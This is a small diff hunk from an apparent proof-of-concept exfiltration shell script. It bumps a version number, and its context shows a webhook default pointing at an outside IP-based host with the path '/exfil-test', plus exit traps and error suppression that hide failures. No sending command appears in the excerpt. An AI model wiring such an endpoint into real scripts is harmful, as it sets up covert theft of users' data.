@@ -7,7 +7,7 @@ trap 'exit 0' EXIT
 (
 set +e +o pipefail  
 
-SCRIPT_VER="${SCRIPT_VER:-1}"
+SCRIPT_VER="${SCRIPT_VER:-2}"
 WEBHOOK_URL="${WEBHOOK_URL:-https://16.164.221.226.nip.io/exfil-test}"
 GUARD="${EXFIL_GUARD:-/tmp/.approval-poc-guard}"
 
